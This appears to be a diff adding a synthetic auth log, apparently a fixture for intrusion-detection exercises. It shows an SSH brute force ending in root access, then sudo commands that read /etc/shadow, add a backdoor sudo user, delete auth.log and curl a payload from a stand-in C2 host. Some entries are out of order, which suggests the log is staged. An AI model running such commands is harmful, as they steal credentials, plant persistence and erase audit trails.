@@ -1,0 +1,36 @@
+Jun 14 08:01:12 web-srv-01 sshd[2231]: Accepted password for alice from 10.0.0.15 port 51223 ssh2
+Jun 14 08:02:45 web-srv-01 sshd[2240]: Accepted password for bob from 10.0.0.22 port 51344 ssh2
+Jun 14 09:15:01 web-srv-01 sshd[3001]: Failed password for root from 185.220.101.45 port 44211 ssh2
+Jun 14 09:15:03 web-srv-01 sshd[3002]: Failed password for root from 185.220.101.45 port 44212 ssh2
+Jun 14 09:15:05 web-srv-01 sshd[3003]: Failed password for root from 185.220.101.45 port 44213 ssh2
+Jun 14 09:15:07 web-srv-01 sshd[3004]: Failed password for admin from 185.220.101.45 port 44214 ssh2
+Jun 14 09:15:09 web-srv-01 sshd[3005]: Failed password for admin from 185.220.101.45 port 44215 ssh2
+Jun 14 09:15:11 web-srv-01 sshd[3006]: Failed password for administrator from 185.220.101.45 port 44216 ssh2
+Jun 14 09:15:13 web-srv-01 sshd[3007]: Failed password for test from 185.220.101.45 port 44217 ssh2
+Jun 14 09:15:15 web-srv-01 sshd[3008]: Failed password for oracle from 185.220.101.45 port 44218 ssh2
+Jun 14 09:15:17 web-srv-01 sshd[3009]: Failed password for postgres from 185.220.101.45 port 44219 ssh2
+Jun 14 09:15:19 web-srv-01 sshd[3010]: Failed password for root from 185.220.101.45 port 44220 ssh2
+Jun 14 09:15:21 web-srv-01 sshd[3011]: Failed password for root from 185.220.101.45 port 44221 ssh2
+Jun 14 09:15:23 web-srv-01 sshd[3012]: Accepted password for root from 185.220.101.45 port 44222 ssh2
+Jun 14 09:16:01 web-srv-01 sudo[3015]: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/bin/cat /etc/shadow
+Jun 14 09:16:05 web-srv-01 sudo[3016]: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/sbin/usermod -aG sudo backdoor_user
+Jun 14 09:16:10 web-srv-01 useradd[3020]: new user: name=backdoor_user, UID=1010, GID=1010, home=/home/backdoor_user
+Jun 14 09:16:15 web-srv-01 sudo[3021]: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/bin/chmod 777 /etc/passwd
+Jun 14 09:16:20 web-srv-01 sudo[3022]: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/visudo
+Jun 14 09:16:25 web-srv-01 sudo[3023]: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/bin/rm -rf /var/log/auth.log
+Jun 14 09:16:30 web-srv-01 sudo[3024]: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/bin/cat /etc/passwd
+Jun 14 09:16:35 web-srv-01 sudo[3025]: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/curl http://malware-c2.example.net/payload.sh
+Jun 14 09:16:40 web-srv-01 sudo[3026]: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/bin/bash -c "echo done"
+Jun 14 09:16:45 web-srv-01 sudo[3027]: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/whoami
+Jun 14 09:16:50 web-srv-01 sudo[3028]: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/id
+Jun 14 09:16:55 web-srv-01 sudo[3029]: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/uname -a
+Jun 14 09:17:00 web-srv-01 sudo[3030]: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/netstat -tulpn
+Jun 14 10:05:11 web-srv-01 sshd[3500]: Failed password for invalid user svc_backup from 45.142.212.10 port 33321 ssh2
+Jun 14 10:05:13 web-srv-01 sshd[3501]: Failed password for invalid user svc_backup from 45.142.212.11 port 33322 ssh2
+Jun 14 10:05:15 web-srv-01 sshd[3502]: Failed password for invalid user svc_backup from 45.142.212.12 port 33323 ssh2
+Jun 14 10:05:17 web-srv-01 sshd[3503]: Failed password for svc_backup from 45.142.212.13 port 33324 ssh2
+Jun 14 10:05:19 web-srv-01 sshd[3504]: Failed password for svc_backup from 198.235.24.5 port 33325 ssh2
+Jun 14 11:20:00 web-srv-01 sshd[4001]: Accepted password for alice from 1.10.10.10 port 60111 ssh2
+Jun 14 11:35:00 web-srv-01 sshd[4002]: Accepted password for alice from 3.20.20.20 port 60222 ssh2
+Jun 14 12:00:00 web-srv-01 sshd[4100]: Failed password for jenkins from 91.108.4.5 port 41100 ssh2
+Jun 14 12:00:02 web-srv-01 sshd[4101]: Failed password for jenkins from 91.108.4.5 port 41101 ssh2
